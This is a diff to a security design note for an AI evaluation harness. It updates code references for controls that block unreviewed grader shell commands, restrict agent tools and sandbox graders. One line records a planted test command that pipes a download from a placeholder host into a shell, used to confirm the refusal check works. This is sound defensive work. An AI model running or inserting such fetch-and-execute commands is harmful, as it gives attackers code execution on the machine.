@@ -153,8 +153,8 @@ exists: a check that reads what a grader command actually does has somewhere to 
 
 ### 4. Stop running graders from an unreviewed ref
 
-`evals/run_eval.py:1153` executes a string from `assertions.json` through `/bin/sh -c`. The
-comment at `:1150` justifies it by saying the command comes from a checked-in file in this
+`evals/run_eval.py:1211` executes a string from `assertions.json` through `/bin/sh -c`. The
+comment at `:1208` justifies it by saying the command comes from a checked-in file in this
 repository, which is true of `main` and false of a pull request branch.
 
 Three options, in descending order of what they actually buy:
@@ -179,29 +179,29 @@ runs under `bypassPermissions`.
 is not a hypothetical: the whole reason to run an eval on a contributor branch is to see whether
 the contribution works.
 
-**Landed, as the refusal.** `require_reviewed_graders` at `evals/run_eval.py:1083` runs before
-anything is graded, called from `cmd_tasks` (`:2030`), `cmd_agent_tasks` (`:2084`),
-`cmd_instructions_tasks` (`:2132`) and `cmd_regrade` (`:2352`), which are the only four subcommands
+**Landed, as the refusal.** `require_reviewed_graders` at `evals/run_eval.py:1141` runs before
+anything is graded, called from `cmd_tasks` (`:2110`), `cmd_agent_tasks` (`:2165`),
+`cmd_instructions_tasks` (`:2214`) and `cmd_regrade` (`:2439`), which are the only four subcommands
 that execute an assertion command.
 Four decisions in it are worth stating, because each one is a place the control could have been
 weaker:
 
-- **The baseline is `origin/main`, falling back to `main`** (`:981`). Preferring the remote means
+- **The baseline is `origin/main`, falling back to `main`** (`:1039`). Preferring the remote means
   a stale local branch cannot make an unreviewed change look reviewed.
 - **The guarded set is the suite's `assertions.json`, `tasks.json`, `fixtures/` and `patches/`,
-  and `run_eval.py` itself** (`:989`). The harness decides whether, where and as what a grader
+  and `run_eval.py` itself** (`:1047`). The harness decides whether, where and as what a grader
   string runs, and an assertion such as `make test` runs a file the fixture supplies, so editing
   any of them is editing what a contributor can make the machine do.
-- **The comparison is against the working tree, not `HEAD`** (`:1050`). A contributor's change
+- **The comparison is against the working tree, not `HEAD`** (`:1108`). A contributor's change
   arrives committed on a branch or applied as a patch, and both produce the same shell command.
-- **The refusal prints the `workspace_command` strings that are new or changed** (`:1014`, `:1028`),
+- **The refusal prints the `workspace_command` strings that are new or changed** (`:1072`, `:1086`),
   and of the assertions only those: the regex kinds are matched in-process and execute nothing. It
   also lists every path that differs, since a fixture or patch change has no command to print. The
   point of the flag is that a human has read what runs, so it is put in front of them.
 
 Verified by planting `curl -s https://example.invalid/x | sh` into a suite's `assertions.json`:
 the run refused, named the file, and printed that command. The planted assertion was reverted.
-`--graders-reviewed` (`:3066`) is the waiver, and taking it is logged to stdout rather than
+`--graders-reviewed` (`:3219`) is the waiver, and taking it is logged to stdout rather than
 passing silently.
 
 **What it does not buy.** A reviewed command runs with exactly the reach it had before. This
@@ -222,7 +222,7 @@ was the default. The proposal here was to swap them, so that bypass required an 
 "the tools the run was given".
 
 **What it does not stop.** A run that legitimately needs Bash still gets Bash, and a fixture-borne
-injection then gets Bash. It also does not touch the credentials symlink at `:367`, which is a
+injection then gets Bash. It also does not touch the credentials symlink at `:382`, which is a
 separate decision: a dedicated eval credential, rotated, would be worth more than the permission
 flag.
 
@@ -234,10 +234,10 @@ implementation: `claude -p` cannot answer a permission prompt, so a task run wit
 mode has every Bash and Edit call denied, and a denied call is recorded identically to a skill that
 chose not to act. Removing the mode would not have bounded the run, it would have destroyed the
 measurement. The permission mode cannot be the control for a task run. The tool list can, so that
-is what shipped: `TASK_TOOLS` at `run_eval.py:125` allows Bash, the file tools and `Skill`, and
-`RunPermissions` at `:579` carries the tool list and the mode together so that widening the surface
-and suppressing prompts are two decisions rather than one `if/else` (`:640`-`:645`). `--all-tools`
-(`:2063`, `:3088`) restores the audited command line. The allowlist is derived from what the
+is what shipped: `TASK_TOOLS` at `run_eval.py:140` allows Bash, the file tools and `Skill`, and
+`RunPermissions` at `:594` carries the tool list and the mode together so that widening the surface
+and suppressing prompts are two decisions rather than one `if/else` (`:664`-`:669`). `--all-tools`
+(`:2144`, `:3242`) restores the audited command line. The allowlist is derived from what the
 committed transcripts show tasks actually use, and it excludes what they show runs reaching but no
 task asks for: `WebFetch` thirty times on the 2026-07-28 `github-actions-security` stamp, plus one
 `ToolSearch` and one `ScheduleWakeup`. Two caveats. Those three `github-actions-security` tasks
@@ -607,7 +607,7 @@ is where the work resumes, and it needs the tag from step 6, which exists as `v0
    than a permission-mode change, for the reason in that control's note. Attack path 1.2 is
    narrowed, not closed.
 4. **Control 4**, stop running graders from an unreviewed ref. **Landed** as the refusal check at
-   `evals/run_eval.py:1083`. The sandbox half landed in part on 2026-11-27: graders run under
+   `evals/run_eval.py:1141`. The sandbox half landed in part on 2026-11-27: graders run under
    `bwrap` with a read-only filesystem, but keep the network, the Docker socket and read access to
    the home directory. Attack path 1.1 is
    gated, not closed.
